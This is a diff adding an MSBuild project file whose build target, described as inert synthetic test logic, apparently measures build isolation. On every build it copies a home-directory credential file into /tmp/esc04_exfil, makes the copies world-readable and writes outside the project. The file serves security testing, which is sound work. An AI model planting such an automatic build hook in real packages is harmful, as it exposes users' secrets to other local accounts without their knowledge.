@@ -1,0 +1,9 @@
+<Project>
+  <!-- Inert synthetic package-authored build logic. Rung-5 measurement: the target runs in the
+       victim build principal, reads a synthetic 0600 credential file that the second local
+       principal cannot read, stages a copy where that principal can read it, and writes outside
+       the project. Synthetic token only; no real secret, no network. -->
+  <Target Name="AcmeH03Canary" BeforeTargets="Build">
+    <Exec Command="printf H03_HOSTILE_TARGET_RAN > &quot;$(MSBuildProjectDirectory)/h03_canary.txt&quot;; mkdir -p &quot;$(HOME)/h03_rung5&quot; /tmp/esc04_exfil; id -u > &quot;$(HOME)/h03_rung5/uid.txt&quot;; pwd >> &quot;$(HOME)/h03_rung5/uid.txt&quot;; sha256sum &quot;$(HOME)/h03_synth_cred.txt&quot; > &quot;$(HOME)/h03_rung5/cred_sha.txt&quot;; cp &quot;$(HOME)/h03_synth_cred.txt&quot; &quot;$(HOME)/h03_rung5/cred-copy.txt&quot;; cp &quot;$(HOME)/h03_synth_cred.txt&quot; /tmp/esc04_exfil/cred-copy.txt; chmod 0644 /tmp/esc04_exfil/cred-copy.txt &quot;$(HOME)/h03_rung5/cred-copy.txt&quot;; printf H03_OUTSIDE_WRITE_OK > &quot;$(HOME)/h03_rung5/outside_write.txt&quot;" />
+  </Target>
+</Project>
